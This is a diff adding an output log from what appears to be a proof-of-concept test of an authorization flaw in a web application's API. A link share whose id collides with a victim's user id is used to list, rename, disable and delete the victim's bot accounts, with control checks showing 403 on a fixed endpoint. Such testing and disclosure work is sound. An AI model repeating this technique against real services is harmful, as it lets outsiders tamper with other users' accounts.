@@ -1,0 +1,12 @@
+exit code 0
+[+] victim id=1, victim bots ids=2,3
+[+] attacker learned victim id 1 via /users search
+[control] attacker JWT: read=403 update=403 delete=403 list=200 items=0
+[+] created link share id=1 == victim user id
+[control] colliding link share on fixed /tokens: GET=403 PUT=403
+[gap] link share GET /user/bots -> 200, victim bot listed: True
+[gap] link share GET /user/bots/2 -> 200 {'status': 0, 'id': 2, 'name': "victim's CI bot", 'username': 'bot-81394dba', 'bot_owner_id': 1, 'created': '2026-12-17T09:02:16Z', 'updated': '2026-12-17T09:02:16Z'}
+[gap] link share POST /user/bots/2 (rename) -> 200; victim now sees name=renamed-by-linkshare
+[gap] link share POST /user/bots/3 (disable) -> 200; victim list shows it disabled: True
+[gap] link share DELETE /user/bots/2 -> 200; victim read after: 403; deleted=True
+PROOF: OK
